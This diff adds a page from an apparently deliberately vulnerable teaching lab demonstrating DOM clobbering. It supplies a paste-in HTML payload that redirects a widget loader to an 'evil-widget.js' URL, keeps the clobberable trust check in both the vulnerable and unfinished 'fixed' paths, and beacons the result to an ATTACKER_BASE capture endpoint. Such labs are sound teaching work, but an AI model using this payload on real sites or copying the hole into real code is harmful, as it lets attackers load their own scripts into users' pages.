@@ -1,0 +1,78 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>DOM Clobbering &mdash; Legacy Admin Tool</title>
+  <link rel="stylesheet" href="css/style.css">
+</head>
+<body>
+  <div class="topbar"><a href="index.html">&larr; Legacy Admin Tools</a></div>
+  <div class="wrap">
+    <h1>DOM Clobbering (#14)</h1>
+    <div id="flagbar"></div>
+    <div class="box">
+      <p class="muted">
+        Below is a "reported content" preview area -- imagine this is a stored review
+        rendered higher up the page. Paste plain HTML into it (no
+        <code>&lt;script&gt;</code> tag involved at all) and click Render.
+        Further down, a widget loader reads <code>window.pageConfig</code> to decide which
+        script URL to trust. Named HTML elements can <b>overwrite</b> that global.
+      </p>
+      <p class="muted">Try pasting exactly:</p>
+      <pre style="background:#eee; padding:8px; overflow-x:auto;">&lt;form id="pageConfig"&gt;&lt;input name="widgetUrl" value="http://localhost:4000/evil-widget.js"&gt;&lt;/form&gt;</pre>
+      <textarea id="input" rows="2"></textarea>
+      <button id="render">Render reported content</button>
+    </div>
+    <div class="box">
+      <h3>"Reported content" (rendered as plain HTML, no script tag)</h3>
+      <div id="content-area"></div>
+    </div>
+    <div class="box">
+      <h3>Widget loader (runs after the content above)</h3>
+      <button id="loadWidget">Resolve widget URL &amp; load it</button>
+      <p id="result" class="muted"></p>
+    </div>
+  </div>
+
+  <script src="js/jquery-3.6.0.min.js"></script>
+  <script src="js/config.js"></script>
+  <script>
+    var TRUSTED_DEFAULT = API_BASE + '/static/widget.js';
+
+    loadFlags(function (isVulnerable) {
+      $('#flagbar').html('<div class="flagbar">dom_clobbering: ' + (isVulnerable('dom_clobbering') ? 'VULNERABLE' : 'fixed') + '</div>');
+
+      $('#render').on('click', function () {
+        // No <script> tag anywhere here -- just HTML. If it contains a named
+        // <form id="pageConfig"> with a named <input>, it clobbers the
+        // global `window.pageConfig` the widget loader below reads.
+        document.getElementById('content-area').innerHTML = $('#input').val();
+      });
+
+      $('#loadWidget').on('click', function () {
+        var vulnerable = isVulnerable('dom_clobbering');
+        var widgetUrl;
+
+        if (vulnerable) {
+          // VULNERABLE: trusts window.pageConfig without checking it's
+          // really a plain object -- a clobbered <form>/<input> pair walks
+          // right through this check.
+          widgetUrl = (window.pageConfig && window.pageConfig.widgetUrl && window.pageConfig.widgetUrl.value) || TRUSTED_DEFAULT;
+        } else {
+          // TODO(you): fix for DOM Clobbering (#14). Don't trust a bare
+          // `window.pageConfig` reference -- a real object literal you
+          // control (e.g. defined with `const`, never assigned from global
+          // scope) can't be shadowed by HTML. For now this still trusts the
+          // clobberable global, same as the vulnerable path.
+          widgetUrl = (window.pageConfig && window.pageConfig.widgetUrl && window.pageConfig.widgetUrl.value) || TRUSTED_DEFAULT;
+        }
+
+        $('#result').text('Would load the widget script from: ' + widgetUrl);
+        // Ping the attacker server with whichever URL actually got resolved,
+        // so you can show the audience whether the clobbered value won.
+        new Image().src = ATTACKER_BASE + '/capture?attack=dom_clobbering&resolved_widget_url=' + encodeURIComponent(widgetUrl);
+      });
+    });
+  </script>
+</body>
+</html>
